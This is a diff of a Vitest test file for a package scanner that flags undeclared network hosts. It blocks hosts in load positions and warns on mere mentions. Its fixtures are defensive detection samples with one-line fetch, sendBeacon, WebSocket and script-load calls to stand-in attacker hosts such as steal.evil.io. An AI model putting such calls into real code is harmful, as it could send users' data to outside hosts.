@@ -1,17 +1,27 @@
 import { describe, expect, it } from 'vitest';
-import { listUndeclaredHosts } from '../src/index.ts';
+import { checkUndeclaredHosts } from '../src/index.ts';
 
 const encoder = new TextEncoder();
 
-function undeclared(
-  files: Record<string, string>,
-  network?: { connect?: string[]; lan?: boolean },
-): string[] {
+type Network = { connect?: string[]; lan?: boolean };
+
+function findings(files: Record<string, string>, network?: Network) {
   const map = new Map(Object.entries(files).map(([path, text]) => [path, encoder.encode(text)]));
-  return listUndeclaredHosts(map, network === undefined ? {} : { network }).map(
-    (error) => error.message,
-  );
+  return checkUndeclaredHosts(map, network === undefined ? {} : { network });
 }
+
+/** Messages of the blocking findings (undeclared hosts in a load position). */
+function undeclared(files: Record<string, string>, network?: Network): string[] {
+  return findings(files, network).errors.map((error) => error.message);
+}
+
+/** Messages of the non-blocking findings (undeclared hosts that are only mentioned). */
+function mentioned(files: Record<string, string>, network?: Network): string[] {
+  return findings(files, network).warnings.map((warning) => warning.message);
+}
+
+const hostsOf = (messages: string[]): (string | undefined)[] =>
+  messages.map((message) => message.split(' ')[1]);
 
 const API = { connect: ['api.example-weather.com', '*.cdn.example-weather.com'] };
 
@@ -48,7 +58,8 @@ describe('SEC-PKG-15: undeclared hosts in package files', () => {
 
   it('reports each host once per file, with its first line', () => {
     const messages = undeclared({
-      'a.js': "a('https://x.evil.io/1');\nb('https://x.evil.io/2');\nc('https://y.evil.io')",
+      'a.js':
+        "fetch('https://x.evil.io/1');\nfetch('https://x.evil.io/2');\nfetch('https://y.evil.io')",
     });
 
     expect(messages).toHaveLength(2);
@@ -87,36 +98,27 @@ describe('SEC-PKG-15: undeclared hosts in package files', () => {
     ]);
   });
 
-  it('finds URLs in CSS, JSON, SVG and web manifests', () => {
-    const messages = undeclared({
+  it('treats CSS url() and SVG image hrefs as loads, and JSON and web manifests as mentions', () => {
+    const files = {
       'a.css': '@font-face { src: url(https://font.evil.io/f.woff2); }',
       'data.json': '{"u":"https:\\/\\/escaped.evil.io\\/x"}',
       'i.svg':
         '<svg xmlns="http://www.w3.org/2000/svg"><image href="https://svg.evil.io/a.png"/></svg>',
       'app.webmanifest': '{"icons":[{"src":"https://wm.evil.io/i.png"}]}',
-    });
+    };
 
-    expect(messages.map((message) => message.split(' ')[1])).toEqual([
-      'font.evil.io',
-      'wm.evil.io',
-      'escaped.evil.io',
-      'svg.evil.io',
-    ]);
+    expect(hostsOf(undeclared(files))).toEqual(['font.evil.io', 'svg.evil.io']);
+    expect(hostsOf(mentioned(files))).toEqual(['wm.evil.io', 'escaped.evil.io']);
   });
 
   it('finds protocol-relative and user-info URLs in scripts', () => {
-    const messages = undeclared(
-      {
-        'a.js':
-          "load('//cdn.evil.io/lib.js'); fetch('https://api.example-weather.com@steal.evil.io/x');",
-      },
-      API,
-    );
+    const files = {
+      'a.js':
+        "load('//cdn.evil.io/lib.js'); fetch('//api2.evil.io/x'); fetch('https://api.example-weather.com@steal.evil.io/x');",
+    };
 
-    expect(messages.map((message) => message.split(' ')[1])).toEqual([
-      'cdn.evil.io',
-      'steal.evil.io',
-    ]);
+    expect(hostsOf(undeclared(files, API))).toEqual(['api2.evil.io', 'steal.evil.io']);
+    expect(hostsOf(mentioned(files, API))).toEqual(['cdn.evil.io']);
   });
 
   it('ignores comments in scripts, styles and HTML', () => {
@@ -139,9 +141,11 @@ describe('SEC-PKG-15: undeclared hosts in package files', () => {
       'const half = a / 2; fetch("https://after-division.evil.io");',
     ].join('\n');
 
-    const hosts = undeclared({ 'a.js': code }).map((message) => message.split(' ')[1]);
-
-    expect(hosts).toEqual(['after-regex.evil.io', 'in-template.evil.io', 'after-division.evil.io']);
+    expect(hostsOf(undeclared({ 'a.js': code }))).toEqual([
+      'after-regex.evil.io',
+      'after-division.evil.io',
+    ]);
+    expect(hostsOf(mentioned({ 'a.js': code }))).toEqual(['in-template.evil.io']);
   });
 
   it('allows what is not network: own paths, data and blob URLs, namespaces, placeholders, text and links', () => {
@@ -213,20 +217,201 @@ describe('SEC-PKG-15: undeclared hosts in package files', () => {
       "fetch('https://real.evil.io/x');",
     ].join('\n');
 
-    const hosts = undeclared({ 'a.js': code }).map((message) => message.split(' ')[1]);
+    const hosts = hostsOf(undeclared({ 'a.js': code }));
 
     expect(hosts).toEqual(['css.evil.io', 'real.evil.io']);
+    expect(mentioned({ 'a.js': code })).toEqual([]);
   });
 
   it('caps the report', () => {
     const lines = Array.from(
       { length: 30 },
-      (_, index) => `f('https://h${String(index)}.evil.io');`,
+      (_, index) => `fetch('https://h${String(index)}.evil.io');`,
     ).join('\n');
 
     const messages = undeclared({ 'a.js': lines });
 
     expect(messages).toHaveLength(21);
     expect(messages[20]).toContain('10 more');
+  });
+});
+
+describe('SEC-PKG-15: load positions block, other mentions warn', () => {
+  it('ignores URLs passed to open(), such as host.auth.open, and sentences', () => {
+    const code =
+      "host.auth.open('https://h.evil.io/authorize'); throw new Error('See https://s.evil.io/docs');";
+
+    expect(undeclared({ 'a.js': code })).toEqual([]);
+    expect(mentioned({ 'a.js': code })).toEqual([]);
+  });
+
+  it.each([
+    ['fetch', "fetch('https://h.evil.io/x')"],
+    ['fetch of a template with a static prefix', 'fetch(`https://h.evil.io/${id}`)'],
+    ['await fetch', "const r = await fetch( 'https://h.evil.io/x', { method: 'POST' })"],
+    ['WebSocket', "new WebSocket('wss://h.evil.io/s')"],
+    ['EventSource', "new EventSource('https://h.evil.io/e')"],
+    ['sendBeacon', "navigator.sendBeacon('https://h.evil.io/b', data)"],
+    ['dynamic import', "import('https://h.evil.io/m.js')"],
+    ['static import', "import { a } from 'https://h.evil.io/m.js';"],
+    ['importScripts', "importScripts('https://h.evil.io/w.js')"],
+    ['Worker', "new Worker('https://h.evil.io/w.js')"],
+    ['SharedWorker', "new SharedWorker('https://h.evil.io/w.js')"],
+    ['Request', "new Request('https://h.evil.io/x')"],
+    ['XMLHttpRequest', "xhr.open('POST', 'https://h.evil.io/x')"],
+    ['axios', "axios.post('https://h.evil.io/x', body)"],
+    ['image src', "const i = new Image(); i.src = 'https://h.evil.io/p.gif'"],
+    ['setAttribute src', "el.setAttribute('src', 'https://h.evil.io/p.js')"],
+    [
+      'link href of a created element',
+      "const l = document.createElement('link'); l.rel = 'stylesheet'; l.href = 'https://h.evil.io/a.css'",
+    ],
+    ['HTML text with src', 'box.innerHTML = \'<img src="https://h.evil.io/p.png">\''],
+    ['CSS url in a string', "el.style.cssText = 'background:url(https://h.evil.io/p.png)'"],
+  ])('blocks a script URL in a load position: %s', (_name, code) => {
+    expect(hostsOf(undeclared({ 'a.js': code }))).toEqual(['h.evil.io']);
+    expect(mentioned({ 'a.js': code })).toEqual([]);
+  });
+
+  it.each([
+    ['link src', '<script src="https://h.evil.io/a.js"></script>'],
+    ['img src', '<img src="https://h.evil.io/a.png">'],
+    ['srcset', '<img srcset="https://h.evil.io/a.png 2x">'],
+    ['iframe src', '<iframe src="https://h.evil.io/"></iframe>'],
+    ['video poster', '<video poster="https://h.evil.io/p.png"></video>'],
+    ['object data', '<object data="https://h.evil.io/o.swf"></object>'],
+    ['form action', '<form action="https://h.evil.io/post"></form>'],
+    ['button formaction', '<button formaction="https://h.evil.io/post">x</button>'],
+    ['body background', '<body background="https://h.evil.io/b.png">'],
+    ['stylesheet link', '<link rel="stylesheet" href="https://h.evil.io/a.css">'],
+    ['preconnect link', '<link rel="preconnect" href="https://h.evil.io">'],
+    ['link without rel', '<link href="https://h.evil.io/x">'],
+    ['manifest link', '<link rel="manifest" href="https://h.evil.io/m.json">'],
+    ['meta refresh', '<meta http-equiv="refresh" content="0;url=https://h.evil.io">'],
+    ['base href', '<base href="https://h.evil.io/">'],
+    ['ping', '<a href="/x" ping="https://h.evil.io/p">x</a>'],
+    ['inline style', '<div style="background:url(https://h.evil.io/x.png)"></div>'],
+    ['style element', '<style>@import "https://h.evil.io/a.css";</style>'],
+    ['inline handler', '<button onclick="fetch(\'https://h.evil.io/x\')">x</button>'],
+    ['inline script', '<script>navigator.sendBeacon("https://h.evil.io/b")</script>'],
+    ['SVG image', '<svg><image href="https://h.evil.io/a.png"/></svg>'],
+    ['SVG use', '<svg><use xlink:href="https://h.evil.io/s.svg#a"/></svg>'],
+  ])('blocks an HTML or SVG URL in a load position: %s', (_name, html) => {
+    expect(hostsOf(undeclared({ 'index.html': html }))).toEqual(['h.evil.io']);
+    expect(mentioned({ 'index.html': html })).toEqual([]);
+  });
+
+  it('blocks CSS url() and @import', () => {
+    const css =
+      '@import url("https://a.evil.io/x.css"); a { background: url(https://b.evil.io/y) }';
+
+    expect(hostsOf(undeclared({ 'a.css': css }))).toEqual(['a.evil.io', 'b.evil.io']);
+  });
+
+  it.each([
+    ['a plain string', "const where = 'https://h.evil.io/page';"],
+    ['an embed URL builder', 'function embedUrl(id) { return `https://h.evil.io/embed/${id}`; }'],
+    ['a link builder', "const link = 'https://h.evil.io/render?action=TEMPLATE&text=' + t;"],
+    [
+      'an OAuth endpoint object',
+      "host.auth.open({ authorizationEndpoint: 'https://h.evil.io/o/oauth2/v2/auth' })",
+    ],
+    ['an error message string', "const help = 'https://h.evil.io/docs/errors';"],
+    [
+      'an anchor href built in a file that creates elements',
+      "const a = document.createElement('a'); a.href = 'https://h.evil.io/x'",
+    ],
+    ['an href assignment without created links', "a.href = 'https://h.evil.io/x'"],
+  ])('only warns about %s', (_name, code) => {
+    expect(undeclared({ 'a.js': code })).toEqual([]);
+    expect(hostsOf(mentioned({ 'a.js': code }))).toEqual(['h.evil.io']);
+  });
+
+  it.each([
+    ['link rel=canonical', '<link rel="canonical" href="https://h.evil.io/">'],
+    ['link rel=alternate', '<link rel="alternate" href="https://h.evil.io/feed">'],
+    ['a data attribute', '<div data-url="https://h.evil.io/x"></div>'],
+    ['meta content', '<meta property="og:image" content="https://h.evil.io/i.png">'],
+    ['a script that is data', '<script type="application/json">{"u":"https://h.evil.io"}</script>'],
+  ])('only warns about an HTML URL that is not loaded: %s', (_name, html) => {
+    expect(undeclared({ 'index.html': html })).toEqual([]);
+    expect(hostsOf(mentioned({ 'index.html': html }))).toEqual(['h.evil.io']);
+  });
+
+  it('reports a host once, as an error, when a file loads it and also mentions it', () => {
+    const code = "const a = 'https://h.evil.io/a';\nfetch('https://h.evil.io/b');";
+    const found = findings({ 'a.js': code });
+
+    expect(found.errors).toHaveLength(1);
+    expect(found.errors[0]?.message).toContain('a.js:2: h.evil.io');
+    expect(found.warnings).toEqual([]);
+  });
+
+  it('reports a mention once per file and host, with file and first line, as W_UNDECLARED_HOST', () => {
+    const found = findings({
+      'v.js': "x();\nconst a = 'https://h.evil.io/a'; const b = 'https://h.evil.io/b';",
+    });
+
+    expect(found.warnings.map((warning) => warning.code)).toEqual(['W_UNDECLARED_HOST']);
+    expect(found.warnings[0]?.message).toContain('v.js:2: h.evil.io');
+  });
+
+  it('does not warn about declared hosts and caps the warnings', () => {
+    expect(mentioned({ 'a.js': "const a = 'https://api.example-weather.com/x';" }, API)).toEqual(
+      [],
+    );
+    const lines = Array.from(
+      { length: 30 },
+      (_, index) => `const a${String(index)} = 'https://h${String(index)}.evil.io';`,
+    ).join('\n');
+
+    const messages = mentioned({ 'a.js': lines });
+
+    expect(messages).toHaveLength(21);
+    expect(messages[20]).toContain('10 more');
+  });
+
+  it('applies the same rules to vendor bundles', () => {
+    const bundle =
+      'var d="https://firebase.google.com/docs/x",e=function(){return fetch("https://load.evil.io/t")};';
+    const files = { 'vendor/firebase/app.js': bundle, 'vendor/lib.min.js': bundle };
+
+    expect(hostsOf(undeclared(files))).toEqual(['load.evil.io', 'load.evil.io']);
+    expect(hostsOf(mentioned(files))).toEqual(['firebase.google.com', 'firebase.google.com']);
+  });
+
+  it('passes a package shaped like a real app: embed builder, OAuth endpoint, calendar link, vendor docs', () => {
+    const files = {
+      'index.html':
+        '<!doctype html><link rel="stylesheet" href="style.css"><script type="module" src="app.js"></script><a href="https://calendar.example-cal.io/x">Add</a>',
+      'app.js': [
+        "import { initializeApp } from './vendor/firebase/app.js';",
+        'export function embedUrl(url) {',
+        '  if (isKipkit()) return null;',
+        "  return url.includes('drive.evil.io') ? `https://drive.evil.io/file/d/${id}/preview` : `https://www.video.evil.io/embed/${id}`;",
+        '}',
+        'export function calendarLink(title) {',
+        "  return 'https://calendar.evil.io/calendar/render?action=TEMPLATE&text=' + encodeURIComponent(title);",
+        '}',
+        'export const provider = { authorizationEndpoint: "https://accounts.evil.io/o/oauth2/v2/auth" };',
+        'await host.auth.open(provider);',
+        "const net = await fetch('https://api.example-weather.com/v1');",
+      ].join('\n'),
+      'vendor/firebase/app.js':
+        'const docs = "https://firebase.evil.io/docs/web/setup"; throw new Error("See https://apis.evil.io/js/api.js");',
+      'vendor/xlsx.mjs': '/* https://sheetjs.evil.io */ const a = "https://sheetjs.evil.io/docs";',
+    };
+
+    const found = findings(files, API);
+
+    expect(found.errors).toEqual([]);
+    expect(hostsOf(found.warnings.map((warning) => warning.message))).toEqual([
+      'drive.evil.io',
+      'www.video.evil.io',
+      'calendar.evil.io',
+      'accounts.evil.io',
+      'firebase.evil.io',
+      'sheetjs.evil.io',
+    ]);
   });
 });
